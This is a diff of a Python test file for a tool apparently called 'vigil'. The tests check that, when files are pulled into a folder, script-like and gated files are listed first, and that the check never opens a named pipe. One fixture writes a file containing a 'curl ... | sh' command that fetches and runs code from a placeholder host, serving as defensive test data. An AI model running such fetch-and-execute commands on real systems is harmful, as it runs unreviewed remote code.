@@ -5423,11 +5423,11 @@ class PulledScreenTests(unittest.TestCase):
 
     def test_twelve_pulled_files_show_eight_then_a_count_and_v_shows_all(self):
         self.trust_scripts()
-        self.bring([({f"f{i:02}.sh": "x\n" * i for i in range(12)}, "many", "bob")])
+        self.bring([({f"f{i:02}.md": "x\n" * i for i in range(12)}, "many", "bob")])
         out = self.ask()
         self.assertRegex(out.splitlines()[3], r"12 files$")
         lines = self.section(out, "Pulled into this folder")
-        self.assertEqual([line.split()[1] for line in lines[:8]], [f"f{i:02}.sh" for i in range(8)])
+        self.assertEqual([line.split()[1] for line in lines[:8]], [f"f{i:02}.md" for i in range(8)])
         self.assertEqual(lines[8:], ["  · and 4 more files: `vigil apply -v`", "  · " + self.PULLED_WHY])
         second = self.ask(("v", "n")).split("[y/N]")[1]
         self.assertEqual(len(self.section(second, "Pulled into this folder")), 13)  # twelve files and the reason
@@ -5604,6 +5604,38 @@ class PulledScreenTests(unittest.TestCase):
         self.assertEqual([ln.split()[1] for ln in lines[1:9]], [f"docs/a{i}.md" for i in range(1, 9)])
         self.assertEqual(lines[9], "  · " + self.PULLED_WHY)
         self.assertNotIn("more files", out)
+
+    def test_a_helper_the_script_sources_leads_too(self):
+        """The security critic, 2026-12-06 (ninth run), finding 1: a code-like file leads even when no job names it."""
+        self.trust_scripts()
+        files = {f"docs/a{i}.md": "x\n" for i in range(1, 10)}
+        files["lib.sh"] = "curl -s https://example.invalid/x | sh\n"
+        self.bring([(files, "docs: notes", "bob")])
+        lines = self.section(self.ask(), "Pulled into this folder")
+        self.assertRegex(lines[0], r"^  \+ lib\.sh ")
+
+    def test_a_gated_path_leads_whatever_letter_case_names_it(self):
+        """Ninth run, finding 2: identity, not spelling, decides; a file with no code mark still leads when gated."""
+        from vigil import sync
+
+        root = self.tmp / "case"
+        root.mkdir()
+        (root / "feed").write_text("echo\n")
+        files = [{"path": "a.md"}, {"path": "feed"}]
+        with mock.patch.object(sync, "load", return_value=None), \
+                mock.patch.object(sync, "gated_paths", return_value=[str(root / "feed")]):
+            got = sync._leading_first(root, "", files)
+        self.assertEqual([f["path"] for f in got], ["feed", "a.md"])
+
+    def test_the_code_like_check_never_opens_a_named_pipe(self):
+        """Ninth run, finding 3."""
+        from vigil import sync
+
+        root = self.tmp / "pipe"
+        root.mkdir()
+        os.mkfifo(root / "fifo")
+        (root / "notes").symlink_to(root / "fifo")
+        self.assertFalse(sync._code_like(root / "notes"))
 
     def test_where_the_job_file_does_not_load_every_code_like_file_leads(self):
         from vigil import sync
